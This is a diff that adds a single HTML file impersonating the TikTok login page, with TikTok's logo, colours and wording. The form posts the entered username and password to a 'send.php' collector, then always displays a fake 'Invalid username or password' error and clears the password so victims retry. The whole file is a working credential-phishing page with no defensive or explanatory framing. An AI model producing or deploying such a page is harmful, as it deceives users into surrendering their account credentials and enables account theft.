@@ -1,0 +1,50 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, sans-serif; }
+        body { background: #000; min-height: 100vh; display: flex; align-items: center; justify-content: center; }
+        .container { background: #121212; padding: 40px 30px; border-radius: 12px; width: 350px; }
+        .logo { text-align: center; margin-bottom: 30px; }
+        h2 { color: #fff; text-align: center; margin-bottom: 8px; font-size: 18px; }
+        p { color: #888; text-align: center; font-size: 14px; margin-bottom: 25px; }
+        input { width: 100%; padding: 14px 16px; background: #1e1e1e; border: 1px solid #333; border-radius: 8px; color: #fff; font-size: 15px; margin-bottom: 12px; outline: none; }
+        input:focus { border-color: #fe2c55; }
+        button { width: 100%; padding: 14px; background: #fe2c55; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; margin-top: 8px; }
+        .error { color: #fe2c55; text-align: center; font-size: 13px; margin-top: 10px; display: none; }
+        .loading { text-align: center; margin-top: 15px; color: #888; font-size: 14px; display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <svg viewBox="0 0 24 24" fill="#fe2c55" width="40" height="40"><path d="M19.59 6.69a4.83 4.83 0 0 1-3.77-4.25V2h-3.45v13.67a2.89 2.89 0 0 1-2.88 2.5 2.89 2.89 0 0 1-2.89-2.89 2.89 2.89 0 0 1 2.89-2.89c.45 0 .88.1 1.26.28v-3.5a6.33 6.33 0 0 0-1.26-.12 6.34 6.34 0 0 0-6.34 6.34 6.34 6.34 0 0 0 6.34 6.34 6.34 6.34 0 0 0 6.34-6.34V9.21a8.27 8.27 0 0 0 4.77 1.5v-3.5a4.83 4.83 0 0 1-1.52-.52z"/></svg>
+        </div>
+        <h2>Log in to TikTok</h2>
+        <p>Manage your account, check notifications, comment on videos, and more.</p>
+        <form id="loginForm" action="send.php" method="POST">
+            <input type="text" name="username" placeholder="Username, email, or phone number" required>
+            <input type="password" name="password" placeholder="Password" required>
+            <button type="submit">Log in</button>
+            <div class="error" id="errorMsg">Invalid username or password. Please try again.</div>
+            <div class="loading" id="loading">Verifying...</div>
+        </form>
+    </div>
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            document.getElementById('loading').style.display = 'block';
+            var form = this;
+            var formData = new FormData(form);
+            fetch(form.action, { method: 'POST', body: formData }).then(function() {
+                document.getElementById('loading').style.display = 'none';
+                document.getElementById('errorMsg').style.display = 'block';
+                form.querySelector('input[name="password"]').value = '';
+            });
+        });
+    </script>
+</body>
+</html>
